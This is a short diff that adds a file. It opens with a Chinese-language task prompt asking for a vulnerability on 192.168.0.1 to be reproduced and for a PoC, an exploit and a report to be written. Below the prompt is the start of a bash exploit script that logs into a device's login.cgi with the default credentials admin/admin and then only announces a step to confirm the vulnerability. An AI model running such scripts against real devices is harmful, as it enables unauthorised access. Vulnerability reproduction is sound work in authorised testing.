@@ -1,0 +1,11 @@
+复现该漏洞，目标ip为192.168.0.1，路由表为route_table_detailed.txt，请你尝试复现该漏洞，首先进行手动复现，成功以后，再撰写poc和exp和漏洞报告，并在vuln目录下的新建漏洞相关文件夹中
+
+# Step 1: 登录
+echo "[*] Step 1: Login..."
+LOGIN_RESP=$(curl -s -c $COOKIE_FILE -X POST "http://$TARGET/login.cgi" \
+  -d "user=admin&password=admin" 2>&1)
+echo "[+] Login done"
+
+echo ""
+echo "[*] Step 2: Confirming vulnerability exists..."
+echo ""
